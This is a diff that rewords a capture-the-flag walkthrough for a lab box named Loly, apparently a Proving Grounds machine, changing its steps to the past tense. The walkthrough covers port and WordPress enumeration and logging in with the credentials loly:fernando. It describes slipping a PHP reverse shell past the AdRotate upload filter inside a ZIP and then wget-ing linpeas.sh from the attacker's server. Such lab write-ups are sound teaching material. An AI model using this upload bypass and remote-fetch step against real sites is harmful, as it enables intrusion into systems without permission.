@@ -2,7 +2,7 @@
 
 ## Initial access
 
-Run `autorecon` to enumerate open ports and services:
+Ran `autorecon` to enumerate open ports and services:
 
 ```
 sudo autorecon 192.168.249.121
@@ -13,9 +13,9 @@ Open ports discovered:
 - **80** — HTTP (nginx 1.10.3 (Ubuntu))
   - `http://192.168.249.121/wordpress/`
 
-Browse to `http://192.168.249.121/` — a default `Welcome to nginx!` page is displayed.
+Browsed to `http://192.168.249.121/` — a default `Welcome to nginx!` page is displayed.
 
-Browse to `http://192.168.249.121/wordpress/` — a WordPress site containing links to `http://loly.lc/wordpress/`. Add `loly.lc` to `/etc/hosts`:
+Browsed to `http://192.168.249.121/wordpress/` — a WordPress site containing links to `http://loly.lc/wordpress/`. Add `loly.lc` to `/etc/hosts`:
 
 ```
 192.168.249.121 loly.lc
@@ -60,13 +60,13 @@ wpscan --url http://loly.lc/wordpress/ -e ap --plugins-detection aggressive --fo
  |  - http://loly.lc/wordpress/wp-content/plugins/adrotate/readme.txt
 ```
 
-Login as `loly` at `http://loly.lc/wordpress/wp-login.php` using `loly:fernando`.
+Logged in as `loly` at `http://loly.lc/wordpress/wp-login.php` using `loly:fernando`.
 
 Explore the AdRotate plugin dashboard at `http://loly.lc/wordpress/wp-admin/admin.php?page=adrotate`. The plugin includes a file upload page at `http://loly.lc/wordpress/wp-admin/admin.php?page=adrotate-media` that accepts `jpg`, `jpeg`, `gif`, `png`, `svg`, `html`, `js`, and `zip` files (max 512KB per file). Zip files are automatically extracted in the upload location.
 
 Uploading a `.php` reverse shell directly is rejected with an `Unexpected error` message. However, compressing a PHP reverse shell into a ZIP archive succeeds — the file is extracted to the banners directory.
 
-Browse to `http://loly.lc/wordpress/wp-content/banners/reverse_shell.php` to trigger the reverse shell, caught with `penelope`:
+Browsed to `http://loly.lc/wordpress/wp-content/banners/reverse_shell.php` to trigger the reverse shell, caught with `penelope`:
 
 ```
 www-data@lab-pg-ubuntu16-loly-245-199:/$ whoami
@@ -85,7 +85,7 @@ bf5067168a91890749106df8cd9ca834
 
 ## Privilege escalation
 
-Upload `linpeas.sh` to the target. On the attacking machine, start a Python HTTP server:
+Uploaded `linpeas.sh` to the target. On the attacking machine, start a Python HTTP server:
 
 ```
 # Host
@@ -102,7 +102,7 @@ www-data@lab-pg-ubuntu16-loly-245-199:/tmp$ which wget
 www-data@lab-pg-ubuntu16-loly-245-199:/tmp$ wget http://192.168.45.189:9001/linpeas.sh
 ```
 
-Run `linpeas.sh` to enumerate privilege escalation vectors:
+Ran `linpeas.sh` to enumerate privilege escalation vectors:
 
 ```
 www-data@lab-pg-ubuntu16-loly-245-199:/tmp$ chmod +x linpeas.sh
